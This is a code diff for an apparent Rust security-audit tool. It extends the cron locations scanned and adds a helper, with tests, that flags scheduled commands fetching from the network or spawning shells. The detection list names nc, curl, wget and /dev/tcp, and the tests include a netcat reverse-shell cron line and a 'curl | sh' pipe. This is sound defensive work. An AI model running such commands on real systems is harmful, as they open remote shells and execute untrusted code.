@@ -54,9 +54,17 @@ fn cron(out: &mut Vec<Finding>) {
         "/etc/cron.daily",
         "/etc/cron.weekly",
         "/etc/cron.monthly",
-        "/etc/periodic", // Alpine
+        "/etc/anacrontab",
+        // Alpine: /var/spool/cron/crontabs is a symlink to /etc/crontabs.
+        "/etc/crontabs",
+        "/etc/periodic/15min",
+        "/etc/periodic/hourly",
+        "/etc/periodic/daily",
+        "/etc/periodic/weekly",
+        "/etc/periodic/monthly",
         "/var/spool/cron",
         "/var/spool/cron/crontabs",
+        "/var/spool/cron/tabs", // SUSE
     ];
     for path in files {
         if !util::exists(path) {
@@ -75,6 +83,16 @@ fn cron(out: &mut Vec<Finding>) {
     }
 }
 
+/// True if a scheduled command pulls from the network or spawns a shell.
+pub(super) fn is_suspicious_command(command: &str) -> bool {
+    let low = command.to_lowercase();
+    // `nc` must be a whole word: "rsync " and "sync " also end in "nc ".
+    low.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| w == "nc")
+        || ["curl", "wget", "ncat", "/dev/tcp", "bash -i", "base64", "python -c", "perl -e"]
+            .iter()
+            .any(|n| low.contains(n))
+}
+
 fn report_cron_file(path: &str, out: &mut Vec<Finding>) {
     let Some(text) = util::read_file(path) else {
         return;
@@ -88,12 +106,7 @@ fn report_cron_file(path: &str, out: &mut Vec<Finding>) {
         return;
     }
     // Louder if the job pulls from the network or spawns a shell.
-    let suspicious = active.iter().any(|l| {
-        let low = l.to_lowercase();
-        ["curl", "wget", "nc ", "ncat", "/dev/tcp", "bash -i", "base64", "python -c", "perl -e"]
-            .iter()
-            .any(|n| low.contains(n))
-    });
+    let suspicious = active.iter().any(|l| is_suspicious_command(l));
     let sev = if suspicious { Severity::High } else { Severity::Low };
     let mut f = Finding::new(
         sev,
@@ -268,5 +281,19 @@ fn walk_suid(dir: &str, depth: u32, out: &mut Vec<String>) {
                 out.push(p);
             }
         }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn suspicious_command_matches_nc_as_a_word() {
+        assert!(is_suspicious_command("* * * * * root nc -e /bin/sh 10.0.0.1 4444"));
+        assert!(is_suspicious_command("/usr/bin/nc 10.0.0.1 4444"));
+        assert!(is_suspicious_command("curl http://x | sh"));
+        assert!(!is_suspicious_command("0 3 * * * root rsync -a /srv /backup"));
+        assert!(!is_suspicious_command("/bin/sync && true"));
     }
 }
